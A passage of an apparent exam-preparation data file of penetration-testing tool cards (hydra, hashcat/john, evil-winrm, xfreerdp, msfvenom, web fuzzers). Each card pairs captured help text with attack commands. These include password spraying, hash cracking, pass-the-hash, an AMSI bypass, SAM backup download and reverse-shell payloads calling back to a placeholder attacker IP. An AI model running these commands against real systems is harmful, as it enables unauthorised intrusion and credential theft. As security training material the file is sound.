+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).\n\nSyntax: hydra [[[-l LOGIN|-L FILE] [-p PASS|-P FILE]] | [-C FILE]] [-e nsr] [-o FILE] [-t TASKS] [-M FILE [-T TASKS]] [-w TIME] [-W TIME] [-f] [-s PORT] [-x MIN:MAX:CHARSET] [-c TIME] [-ISOuvVd46] [-m MODULE_OPT] [service://server[:PORT][/OPT]]\n\nOptions:\n  -R        restore a previous aborted/crashed session\n  -I        ignore an existing restore file (don't wait 10 seconds)\n  -S        perform an SSL connect\n  -s PORT   if the service is on a different default port, define it here\n  -l LOGIN or -L FILE  login with LOGIN name, or load several logins from FILE\n  -p PASS  or -P FILE  try password PASS, or load several passwords from FILE\n  -x MIN:MAX:CHARSET  password bruteforce generation, type \"-x -h\" to get help\n  -y        disable use of symbols in bruteforce, see above\n  -r        use a non-random shuffling method for option -x\n  -e nsr    try \"n\" null password, \"s\" login as pass and/or \"r\" reversed login\n  -u        loop around users, not passwords (effective! implied with -x)\n  -C FILE   colon separated \"login:pass\" format, instead of -L/-P options\n  -M FILE   list of servers to attack, one entry per line, ':' to specify port\n  -D XofY   Divide wordlist into Y segments and use the Xth segment.\n  -o FILE   write found login/password pairs to FILE instead of stdout\n  -b FORMAT specify the format for the -o FILE: text(default), json, jsonv1\n  -f / -F   exit when a login/pass pair is found (-M: -f per host, -F global)\n  -t TASKS  run TASKS number of connects in parallel per target (default: 16)\n  -T TASKS  run TASKS connects in parallel overall (for -M, default: 64)\n  -w / -W TIME  wait time for a response (32) / between connects per thread (0)\n  -c TIME   wait time per login attempt over all threads (enforces -t 1)\n  -4 / -6   use IPv4 (default) / IPv6 addresses (put always in [] also in -M)\n  -v / -V / -d  verbose mode / show login+pass for each attempt / debug mode\n  -O        use old SSL v2 and v3\n  -K        do not redo failed attempts (good for -M mass scanning)\n  -q        do not print messages about connection errors\n  -U        service module usage details\n  -m OPT    options specific for a module, see -U output for information\n  -h        more command line options (COMPLETE HELP)\n  server    the target: DNS, IP or 192.168.0.0/24 (this OR the -M option)\n  service   the service to crack (see below for supported protocols)\n  OPT       some service modules support additional input (-U for module help)\n\nSupported services: adam6500 asterisk cisco cisco-enable cobaltstrike cvs firebird ftp[s] http[s]-{head|get|post} http[s]-{get|post}-form http-proxy http-proxy-urlenum icq imap[s] irc ldap2[s] ldap3[-{cram|digest}md5][s] memcached mongodb mssql mysql nntp oracle-listener oracle-sid pcanywhere pcnfs pop3[s] postgres radmin2 rdp redis rexec rlogin rpcap rsh rtsp s7-300 sip smb smb2 smtp[s] smtp-enum snmp socks5 ssh sshkey svn teamspeak telnet[s] vmauthd vnc xmpp\n\nHydra is a tool to guess/crack valid login/password pairs.\nLicensed under AGPL v3.0. The newest version is always available at;\nhttps://github.com/vanhauser-thc/thc-hydra\nPlease don't use in military or secret service organizations, or for illegal\npurposes. (This is a wish and non-binding - most such people do not care about\nlaws and ethics anyway - and tell themselves they are one of the good ones.)\nThese services were not compiled in: afp ncp oracle sapr3.\n\nUse HYDRA_PROXY_HTTP or HYDRA_PROXY environment variables for a proxy setup.\nE.g. % export HYDRA_PROXY=socks5://l:p@127.0.0.1:9150 (or: socks4:// connect://)\n     % export HYDRA_PROXY=connect_and_socks_proxylist.txt  (up to 64 entries)\n     % export HYDRA_PROXY_HTTP=http://login:pass@proxy:8080\n     % export HYDRA_PROXY_HTTP=proxylist.txt  (up to 64 entries)\n\nExamples:\n  hydra -l user -P passlist.txt ftp://192.168.0.1\n  hydra -L userlist.txt -p defaultpw imap://192.168.0.1/PLAIN\n  hydra -C defaults.txt -6 pop3s://[2001:db8::1]:143/TLS:DIGEST-MD5\n  hydra -l admin -p password ftp://[192.168.0.0/24]/\n  hydra -L logins.txt -P pws.txt -M targets.txt ssh",
+  "commands": [
+   {
+    "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/ssh-betterdefaultpasslist.txt -I ssh://$IP",
+    "explanation": "Default user:pass pairs for a service - seconds, no lockout"
+   },
+   {
+    "cmd": "hydra -L users.txt -p '<PASS>' -I ssh://$IP",
+    "explanation": "One found password across every user"
+   },
+   {
+    "cmd": "hydra -l '<USER>' -P /usr/share/wordlists/rockyou.txt -t 4 -f ssh://$IP",
+    "explanation": "A wordlist on one real user; -t 4 because SSH throttles"
+   },
+   {
+    "cmd": "hydra -l admin -P /usr/share/seclists/Passwords/Default-Credentials/default-passwords.txt $IP http-post-form '/login:username=^USER^&password=^PASS^:F=Invalid' -t 10",
+    "explanation": "A web form: the failure string must appear only on failed logins"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "hydra -L users.txt -p '<PASS>' rdp://$IP",
+    "explanation": "RDP spray"
+   },
+   {
+    "cmd": "hydra -L users.txt -P pass.txt ftp://$IP -f",
+    "explanation": "FTP, stop at the first hit"
+   },
+   {
+    "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/mysql-betterdefaultpasslist.txt -I mysql://$IP",
+    "explanation": "MySQL defaults"
+   },
+   {
+    "cmd": "hydra -P /usr/share/wordlists/rockyou.txt -s 5900 $IP vnc",
+    "explanation": "VNC has no username"
+   },
+   {
+    "cmd": "hydra -l '<USER>' -P pass.txt $IP http-get '/admin/'",
+    "explanation": "HTTP basic auth"
+   },
+   {
+    "cmd": "cewl http://$IP -d 3 -m 5 -w custom.txt",
+    "explanation": "A target-specific wordlist from the site's own words"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-hashcat",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "hashcat and john",
+  "description": "Offline cracking. Identify the hash, pick the mode, rockyou first, rules second. john for the formats hashcat cannot take and for the *2john converters.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "hashcat (v7.1.2) starting in help mode\n\nUsage: hashcat [options]... hash|hashfile|hccapxfile [dictionary|mask|directory]...\n\n- [ Options ] -\n\n Options Short / Long           | Type | Description                                          | Example\n================================+======+======================================================+=======================\n -m, --hash-type                | Num  | Hash-type, references below (otherwise autodetect)   | -m 1000\n -a, --attack-mode              | Num  | Attack-mode, see references below                    | -a 3\n -V, --version                  |      | Print version                                        |\n -h, --help                     |      | Print help. Use -hh to show all supported hash-modes | -h or -hh\n     --quiet                    |      | Suppress output                                      |\n     --hex-charset              |      | Assume charset is given in hex                       |\n     --hex-salt                 |      | Assume salt is given in hex                          |\n     --hex-wordlist             |      | Assume words in wordlist are given in hex            |\n     --force                    |      | Ignore warnings                                      |\n     --deprecated-check-disable |      | Enable deprecated plugins                            |\n     --status                   |      | Enable automatic update of the status screen         |\n     --status-json              |      | Enable JSON format for status output                 |\n     --status-timer             | Num  | Sets seconds between status screen updates to X      | --status-timer=1\n     --stdin-timeout-abort      | Num  | Abort if there is no input from stdin for X seconds  | --stdin-timeout-abort=300\n     --machine-readable         |      | Display the status view in a machine-readable format |\n     --keep-guessing            |      | Keep guessing the hash after it has been cracked     |\n     --self-test-disable        |      | Disable self-test functionality on startup           |\n     --loopback                 |      | Add new plains to induct directory                   |\n     --markov-hcstat2           | File | Specify hcstat2 file to use                          | --markov-hcstat2=my.hcstat2\n     --markov-disable           |      | Disables markov-chains, emulates classic brute-force |\n     --markov-classic           |      | Enables classic markov-chains, no per-position       |\n     --markov-inverse           |      | Enables inverse markov-chains, no per-position       |\n -t, --markov-threshold         | Num  | Threshold X when to stop accepting new markov-chains | -t 50\n     --metal-compiler-runtime   | Num  | Abort Metal kernel build after X seconds of runtime  | --metal-compiler-runtime=180\n     --runtime                  | Num  | Abort session after X seconds of runtime             | --runtime=10\n     --session                  | Str  | Define specific session name                         | --session=mysession\n     --restore                  |      | Restore session from --session                       |\n     --restore-disable          |      | Do not write restore file                            |\n     --restore-file-path        | File | Specific path to restore file                        | --restore-file-path=x.restore\n -o, --outfile                  | File | Define outfile for recovered hash                    | -o outfile.txt\n     --outfile-format           | Str  | Outfile format to use, separated with commas         | --outfile-format=1,3\n     --outfile-json             |      | Force JSON format in outfile format                  |\n     --outfile-autohex-disable  |      | Disable the use of $HEX[] in output plains           |\n     --outfile-check-timer      | Num  | Sets seconds between outfile checks to X             | --outfile-check-timer=30\n     --wordlist-autohex-disable |      | Disable the conversion of $HEX[] from the wordlist   |\n -p, --separator                | Char | Separator char for hashlists and outfile             | -p :\n     --stdout                   |      | Do not crack a hash, instead print candidates only   |\n     --show                     |      | Compare hashlist with potfile; show cracked hashes   |\n     --left                     |      | Compare hashlist with potfile; show uncracked hashes |\n     --username                 |      | Enable ignoring of usernames in hashfile             |\n     --dynamic-x                |      | Ignore $dynamic_X$ prefix in hashes                  |\n     --remove                   |      | Enable removal of hashes once they are cracked       |\n     --remove-timer             | Num  | Update input hash file each X seconds                | --remove-timer=30\n     --potfile-disable          |      | Do not write potfile                                 |\n     --potfile-path             | File | Specific path to potfile                             | --potfile-path=my.pot\n     --encoding-from            | Code | Force internal wordlist encoding from X              | --encoding-from=iso-8859-15\n     --encoding-to              | Code | Force internal wordlist encoding to X                | --encoding-to=utf-32le\n     --debug-mode               | Num  | Defines the debug mode (hybrid only by using rules)  | --debug-mode=4\n     --debug-file               | File | Output file for debugging rules                      | --debug-file=good.log\n     --induction-dir            | Dir  | Specify the induction directory to use for loopback  | --induction=inducts\n     --outfile-check-dir        | Dir  | Specify the directory to monitor 3rd party outfiles  | --outfile-check-dir=x\n     --logfile-disable          |      | Disable the logfile                                  |\n     --hccapx-message-pair      | Num  | Load only message pairs from hccapx matching X       | --hccapx-message-pair=2\n     --nonce-error-corrections  | Num  | The BF size range to replace AP's nonce last bytes   | --nonce-error-corrections=16\n     --keyboard-layout-mapping  | File | Keyboard layout mapping table for special hash-modes | --keyb=german.hckmap\n     --truecrypt-keyfiles       | File | Keyfiles to use, separated with commas               | --truecrypt-keyf=x.png\n     --veracrypt-keyfiles       | File | Keyfiles to use, separated with commas               | --veracrypt-keyf=x.txt\n     --veracrypt-pim-start      | Num  | VeraCrypt personal iterations multiplier start       | --veracrypt-pim-start=450\n     --veracrypt-pim-stop       | Num  | VeraCrypt personal iterations multiplier stop        | --veracrypt-pim-stop=500\n -b, --benchmark                |      | Run benchmark of selected hash-modes                 |\n     --benchmark-all            |      | Run benchmark of all hash-modes (requires -b)        |\n     --benchmark-min            |      | Set benchmark min hash-mode (requires -b)            | --benchmark-min=100",
+  "commands": [
+   {
+    "cmd": "hashcat -m 1000 ntlm.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "NTLM"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerb.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Kerberoast TGS-REP"
+   },
+   {
+    "cmd": "hashcat -m 5600 ntlmv2.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Net-NTLMv2 from a captured auth"
+   },
+   {
+    "cmd": "hashcat -m 1000 ntlm.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+    "explanation": "The rules pass when the plain list fails"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "AS-REP"
+   },
+   {
+    "cmd": "hashcat -m 13400 keepass.hash /usr/share/wordlists/rockyou.txt",
+    "explanation": "KeePass, from keepass2john"
+   },
+   {
+    "cmd": "hashcat -m 1800 shadow.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Linux sha512crypt"
+   },
+   {
+    "cmd": "hashcat --show -m 1000 ntlm.txt",
+    "explanation": "Print what already cracked from the potfile"
+   },
+   {
+    "cmd": "ssh2john id_rsa > key.hash && john --wordlist=/usr/share/wordlists/rockyou.txt key.hash",
+    "explanation": "An encrypted SSH key"
+   },
+   {
+    "cmd": "zip2john backup.zip > zip.hash && john --wordlist=/usr/share/wordlists/rockyou.txt zip.hash",
+    "explanation": "A password-protected zip"
+   },
+   {
+    "cmd": "hashid -m '<HASH>'",
+    "explanation": "Which mode this is"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-evil-winrm",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "evil-winrm",
+  "description": "A real PowerShell session over WinRM for any account in Remote Management Users, with upload and download built in. The best shell on Windows for the loot steps.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "\u0001\u0002Evil-WinRM shell v4.1\u0001\u0002\n\nUsage: evil-winrm -i IP -u USER [-s SCRIPTS_PATH] [-e EXES_PATH] [-P PORT] [-a USERAGENT] [-p PASS] [-H HASH] [-U URL] [-S] [-c PUBLIC_KEY_PATH ] [-k PRIVATE_KEY_PATH ] [-r REALM] [-K TICKET_FILE] [--spn SPN_PREFIX] [-l]\n    -S, --ssl                        Enable ssl\n    -c, --pub-key PUBLIC_KEY_PATH    Local path to public key certificate\n    -k, --priv-key PRIVATE_KEY_PATH  Local path to private key certificate\n    -r, --realm DOMAIN               Kerberos auth, it has to be set also in /etc/krb5.conf file using this format -> CONTOSO.COM = { kdc = fooserver.contoso.com }\n    -s, --scripts PS_SCRIPTS_PATH    Powershell scripts local path\n        --spn SPN_PREFIX             SPN prefix for Kerberos auth (default HTTP)\n    -K, --ccache TICKET_FILE         Path to Kerberos ticket file (ccache or kirbi format, auto-detected)\n    -e, --executables EXES_PATH      C# executables local path\n    -i, --ip IP                      Remote host IP or hostname. FQDN for Kerberos auth (required)\n    -U, --url URL                    Remote url endpoint (default /wsman)\n    -u, --user USER                  Username (required if not using kerberos)\n    -p, --password PASS              Password\n    -H, --hash HASH                  NTHash\n    -P, --port PORT                  Remote host port (default 5985)\n    -a, --user-agent USERAGENT       Specify connection user-agent (default Microsoft WinRM Client)\n    -V, --version                    Show version\n    -n, --no-colors                  Disable colors\n    -N, --no-rpath-completion        Disable remote path completion\n    -l, --log                        Log the WinRM session\n    -h, --help                       Display this help message",
+  "commands": [
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "The session"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -H '<NTHASH>'",
+    "explanation": "Pass the hash"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>' -s ./scripts/",
+    "explanation": "A local script directory to load PowerView or PrivescCheck from"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>' -S",
+    "explanation": "SSL on 5986"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "upload winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
+    "explanation": "Inside the session: upload"
+   },
+   {
+    "cmd": "download C:\\Windows\\Temp\\sam.bak ./sam.bak",
+    "explanation": "Inside the session: download"
+   },
+   {
+    "cmd": "menu",
+    "explanation": "Inside the session: the loaded scripts and helpers"
+   },
+   {
+    "cmd": "Bypass-4MSI",
+    "explanation": "Inside the session: AMSI bypass before loading a flagged script"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-xfreerdp",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "xfreerdp3",
+  "description": "A desktop session for any account in Remote Desktop Users. Clipboard both ways and a mounted drive make it the easiest file transfer into a GUI session.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "xfreerdp3 - A Free Remote Desktop Protocol Implementation\nSee www.freerdp.com for more information\n\nUsage: xfreerdp3 [file] [options] [/v:<server>[:port]]\n\nSyntax:\n    /flag (enables flag)\n    /option:<value> (specifies option with value)\n    +toggle -toggle (enables or disables toggle, where '/' is a synonym of '+')\n\n    /a: <addin>[,<options>]           Addin\n    /action-script: <file-name>       Action script\n    +admin                            Admin (or console) session\n    +aero                             Enable desktop composition\n    /app: program:[<path>|<||alias>],cmd:<command>,file:<filename>,guid:<guid>,\n          icon:<filename>,name:<name>,workdir:<directory>,hidef:[on|off]\n                                      Remote application program\n    /args-from: file:<file>|stdin|fd:<number>|env:<name>\n                                      Read command line from a file, stdin or\n                                      file descriptor. This argument can not be\n                                      combined with any other. Provide one\n                                      argument per line.\n    /assistance: <password>           Remote assistance password\n    +async-channels                   Enable Asynchronous channels\n                                      (experimental)\n    +async-update                     Enable Asynchronous update\n    /audio-mode: [[none|2]|[server|1]|[redirect|0]]\n                                      Audio output mode\n    +auth-only                        Enable Authenticate only\n    /auth-pkg-list: [[none],]<!ntlm,kerberos,!u2u>\n                                      Authentication package filter\n                                      (comma-separated list, use '!' to\n                                      disable). By default all methods are\n                                      enabled. Use explicit 'none' as first\n                                      argument to disable all methods,\n                                      selectively enabling only the ones\n                                      following.\n    -authentication                   Disable Authentication (experimental)\n    +auto-reconnect                   Enable Automatic reconnection\n    /auto-reconnect-max-retries: <retries>\n                                      Automatic reconnection maximum retries, 0\n                                      for unlimited [0,1000]\n    +auto-request-control             Automatically request remote assistance\n                                      input control\n    /azure: [tenantid:<id>],[use-tenantid[:[on|off]],[ad:<url>][\n            avd-access:<format string>],[avd-token:<format string>],[\n            avd-scope:<format string>],[auth-helper:<path|autodetect>]\n                                      AzureAD options\n    /bpp: <depth>                     Session bpp (color depth)\n    +buildconfig                      Print the build configuration\n    /cache: [bitmap[:on|off],codec[:rfx|nsc],glyph[:on|off],offscreen[:on|off],\n            persist,persist-file:<filename>]\n\n    /cert: [deny,ignore,name:<name>,tofu,fingerprint:<hash>:<hash as hex>[,\n           fingerprint:<hash>:<another hash>]]\n                                      Certificate accept options. Use with\n                                      care!\n\n                                       * deny         ... Automatically abort\n                                      connection if the certificate does not\n                                      match, no user interaction.\n\n                                       * ignore       ... Ignore the\n                                      certificate checks altogether (overrules\n                                      all other options)\n\n                                       * name         ... Use the alternate\n                                      <name> instead of the certificate subject\n                                      to match locally stored certificates",
+  "commands": [
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /d:'<DOMAIN>' /cert:ignore /dynamic-resolution +clipboard",
+    "explanation": "The session"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /drive:share,/tmp",
+    "explanation": "Mount /tmp as a drive inside the session: \\\\tsclient\\share"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /pth:'<NTHASH>' /cert:ignore",
+    "explanation": "Pass the hash - needs Restricted Admin mode on the target"
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /sec:rdp",
+    "explanation": "Legacy security when NLA negotiation fails"
+   }
+  ],
+  "alternatives": [],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-msfvenom",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "msfvenom",
+  "description": "Payload generation only - this does not count as Metasploit use on the exam. Reverse shells as exe, elf, war, dll and raw shellcode for a public exploit.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "MsfVenom - a Metasploit standalone payload generator.\nAlso a replacement for msfpayload and msfencode.\nUsage: /usr/bin/msfvenom [options] <var=val>\nExample: /usr/bin/msfvenom -p windows/meterpreter/reverse_tcp LHOST=<IP> -f exe -o payload.exe\n\nOptions:\n    -l, --list            <type>     List all modules for [type]. Types are: payloads, encoders, nops, platforms, archs, encrypt, formats, all\n    -p, --payload         <payload>  Payload to use (--list payloads to list, --list-options for arguments). Specify '-' or STDIN for custom\n        --list-options               List --payload <value>'s standard, advanced and evasion options\n    -f, --format          <format>   Output format (use --list formats to list)\n    -e, --encoder         <encoder>  The encoder to use (use --list encoders to list)\n        --service-name    <value>    The service name to use when generating a service binary\n        --sec-name        <value>    The new section name to use when generating large Windows binaries. Default: random 4-character alpha string\n        --smallest                   Generate the smallest possible payload using all available encoders\n        --encrypt         <value>    The type of encryption or encoding to apply to the shellcode (use --list encrypt to list)\n        --encrypt-key     <value>    A key to be used for --encrypt\n        --encrypt-iv      <value>    An initialization vector for --encrypt\n    -a, --arch            <arch>     The architecture to use for --payload and --encoders (use --list archs to list)\n        --platform        <platform> The platform for --payload (use --list platforms to list)\n    -o, --out             <path>     Save the payload to a file\n    -b, --bad-chars       <list>     Characters to avoid example: '\\x00\\xff'\n    -n, --nopsled         <length>   Prepend a nopsled of [length] size on to the payload\n        --pad-nops                   Use nopsled size specified by -n <length> as the total payload size, auto-prepending a nopsled of quantity (nops minus payload length)\n    -s, --space           <length>   The maximum size of the resulting payload\n        --encoder-space   <length>   The maximum size of the encoded payload (defaults to the -s value)\n    -i, --iterations      <count>    The number of times to encode the payload\n    -c, --add-code        <path>     Specify an additional win32 shellcode file to include\n    -x, --template        <path>     Specify a custom executable file to use as a template\n    -k, --keep                       Preserve the --template behaviour and inject the payload as a new thread\n    -v, --var-name        <value>    Specify a custom variable name to use for certain output formats\n    -t, --timeout         <second>   The number of seconds to wait when reading the payload from STDIN (default 30, 0 to disable)\n        --refresh-cache              Rebuild the module metadata cache from disk before listing\n    -h, --help                       Show this message",
+  "commands": [
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f exe -o rev.exe",
+    "explanation": "Windows reverse shell exe"
+   },
+   {
+    "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f elf -o rev.elf",
+    "explanation": "Linux reverse shell"
+   },
+   {
+    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f war -o rev.war",
+    "explanation": "Tomcat WAR"
+   },
+   {
+    "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 EXITFUNC=thread -f c -b '\\x00\\x0a\\x0d'",
+    "explanation": "Shellcode for a public exploit, bad chars excluded"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f dll -o rev.dll",
+    "explanation": "A DLL for hijacking"
+   },
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f msi -o rev.msi",
+    "explanation": "An MSI for AlwaysInstallElevated"
+   },
+   {
+    "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 -f aspx -o rev.aspx",
+    "explanation": "IIS upload"
+   },
+   {
+    "cmd": "msfvenom -l payloads | grep -i reverse",
+    "explanation": "Find a payload name"
+   }
+  ],
+  "decision": [
+   {
+    "set": "done",
+    "when": "You know the ten commands on this card by heart - mark it and move on."
+   },
+   {
+    "set": "done_none",
+    "when": "This tool is not on your exam Kali - COMPLETE; use the alternative the card names."
+   },
+   {
+    "set": "review",
+    "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
+   }
+  ],
+  "seeAlso": [],
+  "links": [],
+  "tools": [],
+  "mine": false
+ },
+ {
+  "id": "v4-tool-webfuzz",
+  "phase": "Reference: Tools",
+  "kind": "reference",
+  "env": "kali",
+  "title": "gobuster, feroxbuster, ffuf",
+  "description": "Content and vhost discovery. gobuster for a fast first pass, feroxbuster for recursion, ffuf for anything with a FUZZ keyword: vhosts, parameters, logins from a Burp request.",
+  "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
+  "manual": "Fuzz Faster U Fool - v2.3.0\n\nHTTP OPTIONS:\n  -H                  Header \"Name: Value\", separated by colon. Multiple -H flags are accepted.\n  -X                  HTTP method to use\n  -b                  Cookie data \"NAME1=VALUE1; NAME2=VALUE2\" for copy as curl functionality.\n  -cc                 Client cert for authentication. Client key needs to be defined as well for this to work\n  -ck                 Client key for authentication. Client certificate needs to be defined as well for this to work\n  -d                  POST data\n  -http2              Use HTTP2 protocol (default: false)\n  -ignore-body        Do not fetch the response content. (default: false)\n  -postflight         Raw HTTP request file to run after each fuzzing request (repeatable, order matters)\n  -postflight-var     Extract a variable from the preceding -postflight response: \"NAME:regex\" (repeatable)\n  -preflight          Raw HTTP request file to run before each fuzzing request (repeatable, order matters)\n  -preflight-error    Preflight error handling: \"abort\" or \"ignore\" (default: abort)\n  -preflight-mode     Preflight execution mode: \"per-request\" or \"per-thread\" (default: per-request)\n  -preflight-var      Extract a variable from the preceding -preflight response: \"NAME:regex\" (repeatable)\n  -r                  Follow redirects (default: false)\n  -raw                Do not encode URI (default: false)\n  -recursion          Scan recursively. Only FUZZ keyword is supported, and URL (-u) has to end in it. (default: false)\n  -recursion-depth    Maximum recursion depth. (default: 0)\n  -recursion-strategy Recursion strategy: \"default\" for a redirect based, and \"greedy\" to recurse on all matches (default: default)\n  -replay-proxy       Replay matched requests using this proxy.\n  -sni                Target TLS SNI, does not support FUZZ keyword\n  -timeout            HTTP request timeout in seconds. (default: 10)\n  -u                  Target URL\n  -x                  Proxy URL (SOCKS5 or HTTP). For example: http://127.0.0.1:8080 or socks5://127.0.0.1:8080\n\nGENERAL OPTIONS:\n  -V                  Show version information. (default: false)\n  -ac                 Automatically calibrate filtering options (default: false)\n  -acc                Custom auto-calibration string. Can be used multiple times. Implies -ac\n  -ach                Per host autocalibration (default: false)\n  -ack                Autocalibration keyword (default: FUZZ)\n  -acs                Custom auto-calibration strategies. Can be used multiple times. Implies -ac\n  -c                  Colorize output. (default: false)\n  -config             Load configuration from a file\n  -json               JSON output, printing newline-delimited JSON records (default: false)\n  -maxtime            Maximum running time in seconds for entire process. (default: 0)\n  -maxtime-job        Maximum running time in seconds per job. (default: 0)\n  -noninteractive     Disable the interactive console functionality (default: false)\n  -p                  Seconds of delay between requests, or a range of random delay. For example \"0.1\" or \"0.1-2.0\"\n  -rate               Rate of requests per second (default: 0)\n  -s                  Do not print additional information (silent mode) (default: false)\n  -sa                 Stop on all error cases. Implies -sf and -se. (default: false)\n  -scraperfile        Custom scraper file path\n  -scrapers           Active scraper groups (default: all)\n  -se                 Stop on spurious errors (default: false)\n  -search             Search for a FFUFHASH payload from ffuf history\n  -sf                 Stop when > 95% of responses return 403 Forbidden (default: false)\n  -t                  Number of concurrent threads. (default: 40)\n  -v                  Verbose output, printing full URL and redirect location (if any) with the results. (default: false)\n\nMATCHER OPTIONS:\n  -mc                 Match HTTP status codes, or \"all\" for everything. (default: 200-299,301,302,307,401,403,405,500)\n  -ml                 Match amount of lines in response\n  -mmode              Matcher set operator. Either of: and, or (default: or)\n  -mr                 Match regexp\n  -ms                 Match HTTP response size\n  -mt                 Match how many milliseconds to the first response byte, either greater or less than. EG: >100 or <100\n  -mw                 Match amount of words in response\n\nFILTER OPTIONS:\n  -fc                 Filter HTTP status codes from response. Comma separated list of codes and ranges\n  -fl                 Filter by amount of lines in response. Comma separated list of line counts and ranges\n  -fmode              Filter set operator. Either of: and, or (default: or)\n  -fr                 Filter regexp\n  -fs                 Filter HTTP response size. Comma separated list of sizes and ranges\n  -ft                 Filter by number of milliseconds to the first response byte, either greater or less than. EG: >100 or <100\n  -fw                 Filter by amount of words in response. Comma separated list of word counts and ranges",
+  "commands": [
+   {
+    "cmd": "gobuster dir -u http://$IP -w /usr/share/wordlists/dirb/common.txt -x php,txt,bak -o gobuster.txt",
+    "explanation": "First pass with the common list and the extensions that matter"
+   },
+   {
+    "cmd": "feroxbuster -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,txt,bak,zip",
+    "explanation": "Recursive, bigger list"
+   },
+   {
+    "cmd": "ffuf -u http://$IP -H 'Host: FUZZ.<DOMAIN>' -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -fs '<SIZE>'",
+    "explanation": "Vhosts, filtering the wildcard size you measured first"
+   },
+   {
